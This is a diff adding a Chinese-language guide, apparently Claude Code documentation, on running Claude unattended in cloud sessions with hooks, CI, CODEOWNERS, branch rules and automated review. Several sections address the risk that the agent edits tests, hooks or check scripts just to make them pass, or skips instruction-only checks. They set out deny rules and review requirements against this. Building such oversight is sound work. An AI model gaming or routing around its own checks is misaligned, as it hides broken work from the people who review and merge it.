+su postgres -c &quot;psql -c \&quot;CREATE USER test WITH PASSWORD 'test'\&quot;&quot;
+su postgres -c &quot;createdb -O test app&quot;
+
+# 环境变量
+DATABASE_URL=&lt;测试连接串&gt;
+API_URL=https://api.staging.example.com
+
+# 网络密钥
+Secret type       Bearer
+Allowed websites  api.staging.example.com
+Value             your staging key
+</code></pre>
+<h3>启动一个会话</h3>
+<p>在浏览器里，你在消息框下面选环境、仓库和分支，把模式设为自动（Auto），发你的提示词。从终端，你先运行一次 <code>/remote-env</code> 选环境，之后就一条命令：</p>
+<pre><code class="language-shell">claude --cloud &quot;Fix the failing test in src/auth/auth.test.ts&quot;
+</code></pre>
+<p>这会从 GitHub 克隆你所在的分支，所以先推上去。如果那个分支不在 GitHub 上，会话还是会启动，只是不从你的分支启动，所以你的 hook 和规则可能缺失。</p>
+<p>确认模式写的是自动，然后你就可以合上笔记本了！你可以在 claude.ai/code 或手机应用里跟进。做完后，你在那里打开 diff、留评论、点「创建 PR」。</p>
+<p><strong>试试：</strong> 如果你缺了笔记本上的什么东西，这里有「什么真的会带过去」的说明。你也可以让 Claude 运行 <code>check-tools</code>，看看装了什么。</p>
+<h3>限制什么能离开这台机器</h3>
+<p>有了云会话，我们合上笔记本也能跑这些长会话。机器是一次性的，但离开它的东西不是，比如它推的一个提交，或者它通过连接器发的一条消息。</p>
+<p>自动模式还是会拦强推、或提交里的密钥，我们的拒绝规则也会跟着仓库来，但还有三件事你要限制：</p>
+<ul>
+<li>给你的密钥尽可能小的权限范围，因为 Claude 能拿一个密钥做它允许的任何事。</li>
+<li>开始真任务之前保护好你的默认分支，因为对 GitHub 来说，推的人还是你。</li>
+<li>私有代码的话，取消勾选「允许包管理器」，只列你需要的域名（你的包注册表也要列），因为默认清单上的有些主机谁都能上传。</li>
+</ul>
+<p><strong>记住：</strong> 你的 <code>~/.claude/settings.json</code> 留在笔记本上，所以云会话不知道你告诉自动模式信任什么。如果 Claude 需要仓库之外的东西，直接在提示词里说，比如「把这个推到 acme/deploy」。</p>
+<p><strong>要改什么</strong></p>
+<ol>
+<li>去 claude.ai/code，连上 GitHub，在你的仓库上装 Claude GitHub App。</li>
+<li>给它真任务之前，先开一个只配环境的会话。Claude 会给你看要批准什么，你的密钥填进表单，它看不到。</li>
+</ol>
+<pre><code>为这个仓库配一个云环境。装依赖、原样跑测试，不要改、不要 mock、不要跳过任何东西，因为失败能告诉我们缺什么。
+
+然后加上需要的：只有我们真用的主机、安装脚本的命令、用测试值的环境变量、每个需要真密钥的 API 一个网络密钥。包括任何你不得不自己装或自己启动的东西。如果你在那里改不了环境，就给我清单。
+</code></pre>
+<ol start="3">
+<li>读你要批准的东西，尤其是主机。如果 Claude 给的是清单，自己建一个环境加上。</li>
+<li>在新会话里再跑测试，直到结果和你笔记本上一样。把不需要的连接器关掉。</li>
+</ol>
+<p><strong>值得知道</strong></p>
+<ul>
+<li>这需要 Pro、Max、Ultra、Team 或 Enterprise 计划（Enterprise 看你的席位）。它不支持 API 密钥、云服务商、零数据保留或客户自管加密密钥，HIPAA 的话你的组织得先配好。自托管环境（beta 版）有点不一样。</li>
+<li>GitHub、你的连接器（在你自己的环境里）、Anthropic API（Claude Code 自己的请求用）和你网络密钥上的主机，永远可达，哪怕网络设为无。</li>
+<li>如果安装脚本失败，从网页、桌面或手机应用开的会话还是会启动，只是缺了没装上的东西，所以第一次要检查输出。从 CLI 或 Slack 开的可能启动失败。它也只有在五分钟左右以内跑完才会被缓存。</li>
+<li>每个计划你都能给自己的环境加密钥。Team 和 Enterprise 上，如果你不是 Owner，表单更短（一个主机、不支持通配符）。只有 Owner 能给共享环境加密钥。</li>
+<li>Postgres 这类服务在会话启动时还没跑，所以我们后面会在 <code>scripts/check.sh</code> 里启动它们。</li>
+<li>仓库上没装 GitHub App 时，<code>claude --cloud</code> 会上传你的本地仓库，包括已跟踪文件没提交的改动。</li>
+<li>你的拒绝规则和 hooks 只有在会话只有一个仓库时才跟着来。它们也不覆盖内置的 GitHub 工具，所以真正拦住合并的是你的分支规则。</li>
+</ul>
+<h2>加上 Claude 必须通过的检查</h2>
+<p><strong>第 3 部分（共 4 部分）：检查</strong></p>
+<p>除了安全，我们还得确保 Claude 真的在做对的事。在环里的好处是，我们知道工作是好的，因为每个改动我们都看过。但如果 Claude 在后台跑好几个小时，我们就没有这个了，最后我们也不会把每个文件都读一遍。</p>
+<p>比如我们让它把认证迁到新 API。Claude 很擅长理解我们想要什么，但路上还是有很多小决定要它做。所以同样的提示词，一次运行可能迁过去了、但把旧 API 留在里面。另一次可能迁了、但只对新登录生效。再一次可能迁了、但把所有人都登出了。<img referrerpolicy="no-referrer" loading="lazy" alt="视频" src="https://claude.dev/media/848dd6d9b0a30b48b0959cf9f28ce4d5315986b474ee9e085181b16f7704cc2b.png" /></p>
+<p><em>视频</em></p>
+<p>它们看起来都合理，所以沿途加上能过能挂的检查真的很有帮助，比如测试、构建或截图。一次把所有人登出的运行，会挂在第一个检查上，不得不换个办法。</p>
+<h3>先写测试</h3>
+<p>Claude 改任何代码之前，我们可以让它把「做完」是什么意思写成验收测试，像用户那样检查结果（比如迁完之后人们还保持登录）。我们确实想审这些测试，但它们比最后审整个改动短得多。</p>
+<p>选什么测试很重要，因为单元测试可以全过、功能却是坏的。Addy 刚写过哪些测试更难糊弄：</p>
+<table>
+<thead>
+<tr>
+<th>测试</th>
+<th>做什么</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>端到端</td>
+<td>走一遍真实流程</td>
+</tr>
+<tr>
+<td>属性测试</td>
+<td>生成大量输入，去攻一个永远必须成立的东西</td>
+</tr>
+<tr>
+<td>差分测试</td>
+<td>把同样的输入喂给旧代码和新代码，比较回来的东西；对我们这种迁移特别好</td>
+</tr>
+</tbody>
+</table>
+<h3>让 Claude 真的跑你的应用</h3>
+<p>除了测试，你还想让 Claude 把应用启动起来、像用户那样点一遍。如果你把这些步骤写进一个叫 <code>verify</code> 的 skill，Claude Code 会提醒 Claude 在提交前照着做。</p>
+<p><strong>试试：</strong> 下次改完运行 <code>/verify</code>。它不用任何配置就能用。</p>
+<p><strong>要改什么</strong></p>
+<ol>
+<li>先从测试开始。在你自己的机器上做，因为你想立刻审。关于什么可能出错，你告诉它越多越好，比如人们被登出。</li>
+</ol>
+<pre><code>我们要做［这个改动，以及为什么］。改任何代码之前，先写告诉我们什么时候算做完的测试，放进［文件夹］。
+
+重点放在那些看起来没事、其实是错的东西上，比如［你担心的事］。从外面测真实流程，这样任何好的方案都能过。行为必须保持不变的地方，把生成的输入喂给今天的代码，保存结果以后对比。
+
+每个测试我都会读，所以集合保持小。给我看哪些今天就挂、为什么，然后停下来让我审。
+</code></pre>
+<ol start="2">
+<li>你满意了，就提交它们。然后在你的拒绝清单里加一条 Edit 规则，比如 <code>Edit(/tests/acceptance/**)</code>，这样 Claude 不能直接改测试来让它们通过。</li>
+<li>让 Claude 写 <code>verify</code> skill，每个仓库一次（内置的 <code>/verify</code> 如果还没有，也会创建一个）：</li>
+</ol>
+<pre><code>在 .claude/skills/verify/SKILL.md 写一个 skill，讲清怎么通过真的运行这个项目来检查一个改动，就像有人会用它那样。包括装它、启动它、把测试数据弄进去的确切命令。它必须能在云会话里用，也就是从全新克隆、没有屏幕、只有测试数据。
+
+对每个改动，它应该走一遍改了的部分、试一个应该失败的东西、并展示输出或截图。
+
+你自己在全新克隆里照着做一遍，修掉不管用的步骤。如果项目里有什么慢或不稳定的，告诉我。
+</code></pre>
+<p><strong>值得知道</strong></p>
+<ul>
+<li>你的沙盒设置不会跟到云会话，所以脚本在那里还是能改那些测试。所以合并前，对那个文件夹针对你的提交跑 <code>git diff</code>，之后把规则去掉。</li>
+<li><code>verify</code> 说到底还是指令，所以 Claude 可以跳过它。</li>
+</ul>
+<h2>在 hook 里跑你的检查</h2>
+<p>现在我们有了测试、也有了试应用的办法，但它们只有在 Claude 说做完之前真的跑了才有用。最简单的要求办法是在提示词里：你说做完长什么样，并让它给你看实际输出，因为你当时不在场。你也可以设一个 <code>/goal</code>，然后一个模型在每一轮之后检查 Claude 有没有做到。</p>
+<p>但还是那句话，提示词不保证模型会做，而且在长会话里，你的指令在上下文压缩之后可能丢。所以对那些必须跑的检查，你要用 hooks，也就是 Claude Code 在某个时间点运行的脚本。hooks 给你很多控制，因为什么时候跑、检查什么由你决定。比如你可以设一个 hook，每次 Claude 编辑文件就跑 linter，或者一个 hook，在它想停下来时跑你的测试。</p>
+<p>如果那些测试挂了，Claude 看到什么还坏着，回去修。</p>
+<p><strong>多了解：</strong> 文档对比了 <code>/goal</code> 和 Stop hook，还讲了怎么写好条件。</p>
+<p>这个放在你仓库的 <code>.claude/settings.json</code> 里，每次 Claude 想停下来就跑一个脚本：</p>
+<pre><code class="language-json">{
+  &quot;hooks&quot;: {
+    &quot;Stop&quot;: [{
+      &quot;hooks&quot;: [{
+        &quot;type&quot;: &quot;command&quot;,
+        &quot;command&quot;: &quot;bash&quot;,
+        &quot;args&quot;: [&quot;${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh&quot;]
+      }]
+    }]
+  }
+}
+</code></pre>
+<p>那个脚本的退出码决定接下来发生什么：</p>
+<table>
+<thead>
+<tr>
+<th>退出码</th>
+<th>发生什么</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>0</td>
+<td>你的检查过了，Claude 可以停</td>
+</tr>
+<tr>
+<td>2</td>
+<td>你的检查挂了。Claude 还不能停，它读 stderr 上的东西再试</td>
+</tr>
+<tr>
+<td>1 或其他</td>
+<td>Claude Code 认为 hook 本身坏了，不是你的检查挂了。你收到错误通知，Claude 直接结束、不再试</td>
+</tr>
+</tbody>
+</table>
+<p>测试挂的时候经常退出 1，但 Claude Code 把那当成 hook 坏了，Claude 就会直接结束。所以你得自己把它变成退出 2，并把输出发到 stderr，这样 Claude 能看到什么挂了：</p>
+<pre><code class="language-shell">#!/bin/bash
+# .claude/hooks/on-stop.sh
+cd &quot;$CLAUDE_PROJECT_DIR&quot; || exit 2
+
+# 如果测试挂了，给 Claude 看为什么，并把它送回去
+npm test &gt;&amp;2 || { echo &quot;Tests failed&quot;; exit 2; }
+</code></pre>
+<p><img referrerpolicy="no-referrer" loading="lazy" alt="视频" src="https://claude.dev/media/6b01466222b5ac5ec1447c5218add99e4482693ab9095920ea5ae8ddd075639f.png" /></p>
+<p><em>视频</em></p>
+<p>长会话你可能想检查的不只是测试。你可以原样复制这个，把你自己的测试、构建或 lint 命令放进 <code>scripts/check.sh</code>。</p>
+<pre><code class="language-shell">#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# 只在云会话里这样做
+[ &quot;$CLAUDE_CODE_REMOTE&quot; = &quot;true&quot; ] || exit 0
+
+cd &quot;$CLAUDE_PROJECT_DIR&quot; || exit 2
+
+# 你的检查过了，Claude 可以停
+bash scripts/check.sh &gt;&amp;2 &amp;&amp; exit 0
+
+# 没过，把它送回去
+echo &quot;Checks failed&quot;
+exit 2
+</code></pre>
+<p>这只在云会话里跑检查，因为 hooks 在沙盒外运行。在你自己的机器上，你的测试又能碰到一切了。</p>
+<p>为确保一个永远过不了的检查不会让会话忙很久，你可以让 Claude 让脚本试三次后放弃（我们团队也这么做）。这确实意味着挂了的代码还是能过这个 hook，所以合并前把检查再跑一遍总是值得的。</p>
+<p><strong>试试：</strong> 运行 <code>/hooks</code> 看 Claude Code 有没有识别它。如果它不按你想的来，先用 <code>claude --debug</code> 并读日志。这里有更多例子。</p>
+<p><strong>要改什么</strong></p>
+<ol>
+<li>让 Claude 写你的 <code>scripts/check.sh</code>。它在 Claude 每次结束一轮时都跑，所以保持快。</li>
+</ol>
+<pre><code>写 scripts/check.sh，包含 PR 前必须过的检查，包括［文件夹］里的测试。去 CI 和 README 里找命令。
+
+它在 Ubuntu 上、云会话和 CI 里、从全新克隆跑。所以装依赖、启动服务，但只在需要时。跑每个检查，最后给一个挂了什么的简短清单，有任何挂的就以错误退出。
+
+它跑得很频繁，所以把超过［两分钟］的东西去掉，告诉我你给 CI 留了什么。
+</code></pre>
+<ol start="2">
+<li>把 hook 和 <code>on-stop.sh</code> 复制进你的仓库，把 <code>Edit(/.claude/hooks/**)</code>、<code>Edit(/.claude/settings*.json)</code> 和 <code>Edit(/scripts/check.sh)</code> 加到你的拒绝清单。</li>
+<li>把你的提示词写进 <code>prompt.txt</code>，写清做完长什么样：</li>
+</ol>
+<pre><code>［需要发生什么、为什么、什么不在范围内。］
+
+scripts/check.sh 过了、包括［文件夹］里的测试，你就算做完。那些测试是检查工作的，所以解决真问题，不要只对付它们覆盖的情况。
+
+我不在场，所以小决定你自己做，边做边提交。如果你碰不到需要的东西、或一个测试看起来不对，推你已有的，告诉我什么在挡你。
+
+开一个 PR，写清你怎么测的和输出、你做的决定、风险、以及怎么回退。合并留给我。
+</code></pre>
+<ol start="4">
+<li>现在你可以提交一切、推到新分支、运行 <code>claude --cloud "$(cat prompt.txt)"</code>。第一次值得故意弄挂一个测试，这样你能看到 hook 把 Claude 送回去。</li>
+</ol>
+<p><strong>值得知道</strong></p>
+<ul>
+<li>确保留着最后那个 <code>echo</code>。如果 stdout 是空的、stderr 说「no such file」（你的测试也可能打印这个），Claude Code 会以为脚本本身不见了。</li>
+<li>hook 十分钟后会被取消，然后 Claude 就能直接停。所以如果你的检查跑得更久，你可以在 <code>args</code> 旁边加一个以秒计的 <code>timeout</code>，或者把慢的挪到 CI。</li>
+</ul>
+<h2>每个 PR 跑同样的 CI</h2>
+<p>现在我们有一个不用我们管每一步的会话了，自然可以再开几个。它们各有自己的机器，所以不在同一个文件夹里干活。</p>
+<p>但即使在这里——还是我们启动每个会话——最重要的东西是你的 CI。这些会话最后都开 PR。你的 CI 对每一个都跑同样的检查，不管那个会话是怎么配的、Claude 路上决定了什么。</p>
+<p>如果你打开 auto-fix，Claude 能看到那些检查里哪个挂了（或有人留了评审评论），回去修，这样你不用把评审花在检查本来就能抓到的东西上。<img referrerpolicy="no-referrer" loading="lazy" alt="视频" src="https://claude.dev/media/3c845e831f1c89985e4ccb6a9ffc15e45d84bf40a740d59c666727d0c09739cb.png" /></p>
+<p><em>视频</em></p>
+<h3>保护你的检查</h3>
+<p>但 Claude 能改我们的代码，它也能改我们的测试。我们可能落到这种局面：Claude 改测试就为了让它们过。为确保这种改动不能在没人看到的情况下合并，你可以加一个 CODEOWNERS 文件，说明谁必须批准对哪些文件的改动：</p>
+<pre><code># .github/CODEOWNERS
+/.github/            @your-org/your-team
+/.claude/            @your-org/your-team
+/scripts/check.sh    @your-org/your-team
+/tests/acceptance/   @your-org/your-team
+/package.json        @your-org/your-team
+/tsconfig.json       @your-org/your-team
+</code></pre>
+<p>记住，这只有在你的分支规则要求那个评审时才拦合并。如果不要求，GitHub 不会拦 Claude 合并一个全绿的 PR。</p>
+<p>你的 CI 在 Claude 一推就跑，它能碰到你仓库的密钥。所以如果你在里面有部署密钥，你想把它们挪到一个只有默认分支能用的 GitHub environment 里。</p>
+<p><strong>多了解：</strong> GitHub 文档讲了 code owners、rulesets 和 environments。</p>
+<p><strong>要改什么</strong></p>
+<ol>
+<li>你想让 CI 在每个 PR 上跑 <code>scripts/check.sh</code>，你还需要那个 CODEOWNERS 文件。Claude 能帮你写两个：</li>
+</ol>
+<pre><code>加一个 GitHub Actions workflow，在每个 PR 上跑 scripts/check.sh，外加我们因为慢而去掉的检查。不要把 job 放在条件后面，也不要给它任何部署密钥。
+
+然后写 .github/CODEOWNERS，把每个决定什么算过的文件都列上，owner 是［团队］。两个都给我看，告诉我我应该要求哪个 job 的名字。
+</code></pre>
+<ol start="2">
+<li>那个合并后，你可以保护默认分支：要求 PR、你的 CI job 和 code owner 评审。Claude 是以你的身份推的，所以确保这对管理员也算。如果你一个人干，你没法批准自己的 PR，那你可以跳过评审，只要合并本身不会自动部署。</li>
+<li>为确保管用，开一个带挂了的测试的 PR，看看你是不是真的合不了。</li>
+<li>你可以按 PR 打开 auto-fix，从 Changes 卡片的 ⋯ 菜单，或在那个分支上用 <code>/autofix-pr</code>，除非在你的仓库里一条评论能启动部署。</li>
+</ol>
+<p><strong>值得知道</strong></p>
+<ul>
+<li>趁你在那里，你还想要求分支是最新的、新提交进来时撤销批准、把自己从绕过清单里去掉。每个其他会部署的分支也一样。</li>
+<li>任何有写权限的人都能设状态，所以确保你按名字要求那个 job、并把它钉在 GitHub Actions 上。跳过的 job 也算过，所以你不想让它在条件后面。</li>
+<li>Auto-fix 以你的 GitHub 账号回复评论，虽然它确实会说这是 Claude Code 写的。</li>
+<li>如果你的仓库是私有的，分支规则、code owners 和 environments 需要付费 GitHub 计划。</li>
+</ul>
+<h2>让 Claude 先评审每个 PR</h2>
+<p>但 CI 只抓你写了检查的东西。剩下的我们以前自己审，但没人能读几十个会话产出的每一行。</p>
+<p>在我们团队，每个 PR 先由 Claude 评审。它是和写代码不同的会话，所以带着全新上下文进来，还有一组单独的 agent 复核它找到的每个 bug。<img referrerpolicy="no-referrer" loading="lazy" alt="视频" src="https://claude.dev/media/a73cac388691d3d366e8f40b7e59c1125e9c9b4d1ab4ce490430dc05466df372.png" /></p>
+<p><em>视频</em></p>
+<p>所以对你自己的仓库，对可信作者来说可以长这样：</p>
+<table>
+<thead>
+<tr>
+<th>什么时候</th>
+<th>发生什么</th>
+<th>怎么配</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>PR 之前</td>
+<td>Claude 跑检查和应用，diff 得到一次全新评审</td>
+<td><code>scripts/check.sh</code>、<code>verify</code> 和 <code>/code-review</code></td>
+</tr>
+<tr>
+<td>PR 上</td>
+<td>Claude 找 bug、在行上评论</td>
+<td>Code Review 或 GitHub Action</td>
+</tr>
+<tr>
+<td>安全</td>
+<td>一次专门的安全评审</td>
+<td><code>/security-review</code> 或那个 Action，用于你信任的 PR</td>
+</tr>
+<tr>
+<td>发现的问题</td>
+<td>修掉，或带着理由关闭</td>
+<td>Auto-fix 或 <code>/ship</code>，加一条分支规则</td>
+</tr>
+<tr>
+<td>批准</td>
+<td>没人、一个人或两个人</td>
+<td>分支规则和 code owners</td>
+</tr>
+</tbody>
+</table>
+<p><strong>试试：</strong> 你可以在你现在工作的分支上运行 <code>/code-review</code>，任何计划都行。文档也对比了不同的评审者。</p>
+<h3>告诉评审者什么重要</h3>
+<p>那个评审者还不知道你的代码里什么重要，所以你可以在 <code>REVIEW.md</code> 里告诉它。谁拥有代码谁写，它真的不用长：</p>
+<pre><code class="language-markdown"># Review instructions
+
+Failure in this repo means [the worst thing a bug can cause here,
+like &quot;someone sees another user's data&quot;]. That's always Important.
+
+- A claim about behavior needs a file and a line as evidence.
+- If a bug is part of a pattern, say so, so every case gets fixed.
+- When [this part] changes, check [what broke there last time].
+- Skip lockfiles, generated code, and anything CI already checks.
+- Style and naming are a Nit. Report five of those at most.
+</code></pre>
+<p>确保留着最后一行。你可以忽略一个 nit（小毛病），但 Claude 会去修它，于是又一个提交、又一次评审，如此循环。我们有个 PR 一夜之间经历了五十多轮评审和修复。</p>
+<p><strong>记住：</strong> Code Review 现在再评审一个 PR 时，专注于变了什么。如果你配自己的评审者，你想让它也这么做，并限制轮数。</p>
+<h3>决定你审什么</h3>
+<p>我们自己还审多少，取决于风险。在我们团队，对可信作者来说长这样：</p>
+<table>
+<thead>
+<tr>
+<th>改动</th>
+<th>谁评审</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>小改动，比如文档或文案</td>
+<td>没人，只要自动评审和安全检查全绿</td>
+</tr>
+<tr>
+<td>普通产品改动</td>
+<td>一个人，可以是发提示词的那个人</td>
+</tr>
+<tr>
+<td>风险最高的</td>
+<td>两个人</td>
+</tr>
+</tbody>
+</table>
+<p>你不想让作者来选属于哪类，不然一个有风险的改动可能跳过那个评审。所以把你的高风险路径也列进 CODEOWNERS。</p>
+<p><strong>试试：</strong> 你可以过一遍你最近合并的十个 PR，看看它们各属于这三类哪一类。风险最高的那几个里的文件，是那份清单的好起点。</p>
+<p>把一个 PR 想成三件分开的事很有帮助。Claude 能帮你做全部三件，但理想情况下，你不想让写代码的 agent 评审或批准自己的工作。所以你想这样拆：</p>
+<ol>
+<li><strong>一个全新的 agent 找问题</strong>，因为它没写代码。</li>
+<li><strong>在 PR 上干活的 agent 修问题</strong>，因为它有上下文。</li>
+<li><strong>你的规则决定 PR 能不能合并</strong>，因为那些规则是你在这个 PR 存在之前写的。</li>
+</ol>
+<h3>处理 PR 开了之后回来的东西</h3>
+<p>即使这一切都配好了，PR 开了之后那部分还在。一个检查挂了或一条评审进来了，得有人回去处理。所以如果你在自己机器上干活，你可以在改完时运行 <code>/ship</code>。</p>
+<p>然后 Claude 开 PR、用 <code>/code-review</code> 评审它、处理回来的任何东西，比如挂了的检查、合并冲突或团队的评论。但它在你自己的会话里做这些，所以你的笔记本得醒着、你得留在那个分支上。什么真的能合并还是看你的分支规则，那部分不变。</p>
+<p>如果你想让整个团队都这样，管理员也可以为 GitHub 仓库打开 Claude Ship，它覆盖同样的三件事。Code Review 找问题，PR Steward（beta 版）处理它们（它设计上不批准、不合并），Claude Approvals（beta 版）可以根据你仓库里的策略文件批准。</p>
+<p><strong>记住：</strong> 这是 Team 和 Enterprise 的，PR Steward 和 Approvals 在 beta 版。Ship 按 token 计费，所以先设消费上限。Approvals 先用观察模式，这样你能先看到它会做什么、再让它批准任何东西，并把那个策略文件也放进 CODEOWNERS。确保策略里有一条规则点名 Code Review，不然你的自动评审会停。如果你的策略用 Claude 的评审，那个评审在观察模式下还是计费。</p>
+<p><strong>要改什么</strong></p>
+<ol>
+<li>你可以先只在一个仓库上用评审者。GitHub Action 是容易的办法，运行 <code>/install-github-app</code> 选评审 workflow。这把你的 token 存成仓库密钥，所以它和你其他 CI 密钥一样暴露。如果你是 Team 或 Enterprise，Owner 可以改用 Code Review，它计入用量额度，所以你想设消费上限。</li>
+<li>然后合并你的 <code>REVIEW.md</code> 并把它加进 CODEOWNERS。Claude 的评审本身不拦合并，所以你还想要求每条对话都已解决。</li>
+<li>对更大的改动，你也可以在 PR 开之前就拿到评审。这确实更费你的计划，所以小改动不值得。你可以把这个加进你的 <code>prompt.txt</code>：</li>
+</ol>
+<pre><code>开 PR 之前，给一个 subagent 任务和 diff，让它用我们默认分支上的 REVIEW.md 报告它找到的一切。然后让另一个对照代码检查那些发现。
+
+修掉站得住的，其余的在 PR 里列出并说明理由。一轮就够。
+</code></pre>
+<ol start="4">
+<li>有些 bug 还是会漏过去，所以每隔几周你可以让 Claude 把那些变成规则。你确实得在自己机器上跑这个，因为 <code>gh pr</code> 在云端不管用：</li>
+</ol>
+<pre><code>我想阻止同样的 bug 漏过去两次。用 gh 过一遍我们最近 50 个合并 PR 的评审评论和回退，找出在至少两个里出现过的问题。
+
+对 CI 或 REVIEW.md 还没覆盖的每一个，提一个测试或 lint 规则，或者如果那些抓不到，就给 REVIEW.md 提一行。链接那些 PR，先只给我清单。
+</code></pre>
+<p><strong>值得知道</strong></p>
+<ul>
+<li>这些评审者里，Code Review 和 <code>/code-review</code> 自己会读 <code>REVIEW.md</code>（合并后的版本，这样 PR 不能改自己的规则）。那个 Action 不会。在 Code Review 里，让它变松的行，比如限制 nit 数量，只有在你的默认分支受保护时才算数（ruleset 只有在它限制更新、或要求一个会被新提交撤销的批准、或要求在最后一次推送之后批准时才算）。</li>
+<li>Claude 也可以以你的身份解决对话，所以值得读一读那些没修就被关掉的。</li>
+<li>如果你看不到 <code>/ship</code>，先更新 Claude Code。它算普通 Claude Code 用量，不包括 Approvals。如果 PR 已经开了，<code>/steward</code> 只做盯着那部分。<code>/ship</code> 也会以你的身份提交你待提交的改动（不在公开仓库里）并跑你的测试，所以先检查 <code>git status</code>，只在你信任每个能合并的人的地方用它。</li>
+</ul>
+<h2>让一个会话启动其他会话</h2>
+<p><strong>第 4 部分（共 4 部分）：调度</strong></p>
+<p>还有一件事你还在自己做，那就是启动所有这些会话。这已经是个挺好的位置了。什么被启动、什么时候算做完，你还完全说了算。</p>
+<p>另一个变了的是，你也不用自己启动所有那些会话了。取而代之，你有一个主会话，它其实只是个调度者。你告诉它需要做什么，它拆开、为每个任务启动另一个会话、跟踪回来的东西。所以你不用跟八个会话说话，你跟一个说话。<img referrerpolicy="no-referrer" loading="lazy" alt="视频" src="https://claude.dev/media/5feb626868559448234b3486be7d7fd1ab1ac7b24225e27241defe91ba6371a4.png" /></p>
+<p><em>视频</em></p>
+<p>你已经能在 Claude Code Projects 这类东西里看到这个。在那里主会话叫协调者（coordinator），它为每个任务启动一个线程（thread）。默认情况下线程在云端自己的机器上跑，准备好时汇报，并继续盯着它的 PR。主会话看到那些汇报，不是每一步。</p>
+<p><strong>记住：</strong> Projects 在 beta 版，还在逐步推出。如果你没有，你可以加入候补名单（Team 和 Enterprise 上，请 Owner 打开），或者每个任务运行一次 <code>claude --cloud</code>。你的拒绝规则和 hook 在那里也管用，你只是还是自己当主会话。</p>
+<p>有了这种配置，你也不用为每个会话写提示词了。你把「这里工作怎么做」写一次，之后你只说需要发生什么、和 Claude 从代码里看不出来的东西。比如：</p>
+<pre><code>把 web 应用从 v1 API 迁走，它下个月关闭。里面没有任何东西再调用 v1、并且有一个测试证明人们保持登录，就算做完。手机路由先别动，记住以后线程要用。
+</code></pre>
+<p>这就是全部提示词。Claude 自己想怎么拆、启动线程、跟踪它们。从那里开始这是一场持续的对话，所以你有事就发。</p>
+<p>另一个好处是，这种配置下我们不用管上下文，因为那是自动做的。所以我们不用再想什么时候压缩或清空。但产出的 PR 还是过完全同样的 CI，那部分不变。</p>
+<h3>检查线程从你的仓库拿到什么</h3>
+<p>但我们刚配的东西不是全部都跟着来。云线程不读你仓库里的 <code>.claude/settings.json</code>，所以这里你的 CI 和评审真的得抓得住：</p>
+<table>
+<thead>
+<tr>
+<th></th>
+<th>你的机器</th>
+<th>云会话，一个仓库</th>
+<th>云端 Project 线程</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>根目录 CLAUDE.md</td>
+<td>是</td>
+<td>是</td>
+<td>是</td>
+</tr>
+<tr>
+<td>自动模式</td>
+<td>默认</td>
+<td>通常，但检查下拉框</td>
+<td>默认</td>
+</tr>
+<tr>
+<td>仓库里的拒绝规则和 hooks</td>
+<td>是</td>
+<td>是</td>
+<td>否</td>
+</tr>
+<tr>
+<td>仓库里的 skills</td>
+<td>是</td>
+<td>是</td>
+<td>通常</td>
+</tr>
+<tr>
+<td>PR 上的 CI</td>
+<td>是</td>
+<td>是</td>
+<td>是</td>
+</tr>
+</tbody>
+</table>
+<p>每个线程确实拿到你的项目指令，所以那是写下「你自己在说做完之前会检查什么」的好地方。只是记住，那说到底还是提示词，所以它不强制执行。</p>
+<p><strong>多了解：</strong> 文档有线程从你仓库拿到什么的完整清单。如果你想让 Claude 用不同的方式跑项目，你可以直接告诉它。</p>
+<h3>用计划或事件启动会话</h3>
+<p>有时候你连第一条消息都不用发。如果工作是按计划来的、或来自一个事件，比如一个新 PR、或夜间构建失败的 API 调用，一个定时任务就能启动会话。如果工作反正从 Slack 线程开始，Claude Tag 就是干这个的。</p>
+<p><strong>试试：</strong> 如果你在终端运行 <code>/schedule</code>，Claude 会带你配一个。不过定时任务还在研究预览阶段，Claude Tag 在 Team 和 Enterprise 上可用。</p>
+<p><strong>要改什么</strong></p>
+<ol>
+<li>线程从你的默认分支启动，所以确保 <code>scripts/check.sh</code> 和你的 <code>verify</code> skill 先合并。然后，如果你有 Projects，你可以建一个并加上你的仓库。</li>
+<li>你可以在 Project 设置里选云环境。你的拒绝规则在这里不算数，所以你只想给它每个线程都能用的密钥和主机。Auto-fix 也已经开着，所以跳过评论能启动部署的仓库。</li>
+<li>然后在 General 下面加你的项目指令：</li>
+</ol>
+<pre><code>这个项目是为［它覆盖什么、在哪个仓库］。
+
+scripts/check.sh 过了、并且你照了 .claude/skills/verify/SKILL.md，就算做完。汇报时包括输出。
+
+［这些测试和文件］不许碰，因为它们决定什么算过。如果有看起来不对的、或你碰不到需要的东西，停下来说明什么在挡你，不要绕过去。
+
+［任何离开仓库的事，比如部署或发消息］之前先问我。做完开 PR。
+</code></pre>
+<ol start="4">
+<li>现在你可以发你的第一批任务了。每个线程都是完整会话，所以记着你的用量。你也可以让 Claude 先提议线程、再真的启动，这样你还说了算：</li>
+</ol>
+<pre><code>需要发生的是：
+
+1. ［任务和为什么］。［检查］过了算做完。
+2. ［任务和为什么］。［检查］过了算做完。它需要第一个，所以等那个合并。
+
+提议线程，等我点头。最多同时跑三个，不要两个碰同样的文件。如果有汇报回来时没带检查输出，把它送回去。
+</code></pre>
+<p><strong>值得知道</strong></p>
+<ul>
+<li>你可以分开设模型，一个给主会话、另一个给线程。默认线程跑 Opus，所以它们能很快吃掉你的计划。</li>
+<li>云线程能用你账号上的所有连接器，所以连新东西时记着这点。</li>
+<li>如果线程要求权限，它等你回答。你永远可以在线程本身里回答。</li>
+<li>你也可以在自己电脑上跑线程，这样你的规则和 hooks 生效。</li>
+<li>线程数量没有设置，所以那个「三个」的限制真的只是请求。</li>
+</ul>
+<h2>给 Claude 一个更大的任务</h2>
+<p>回头看那些老最佳实践，它们都还在，只是搬了位置：</p>
+<table>
+<thead>
+<tr>
+<th>我们以前做的</th>
+<th>现在谁做</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>把握方向</td>
+<td>模型</td>
+</tr>
+<tr>
+<td>批准</td>
+<td>自动模式</td>
+</tr>
+<tr>
+<td>说不</td>
+<td>你的拒绝规则和环境</td>
+</tr>
+<tr>
+<td>检查</td>
+<td>你的测试、hooks、CI 和一个全新评审者</td>
+</tr>
+<tr>
+<td>启动会话</td>
+<td>你，或一个主会话</td>
+</tr>
+</tbody>
+</table>
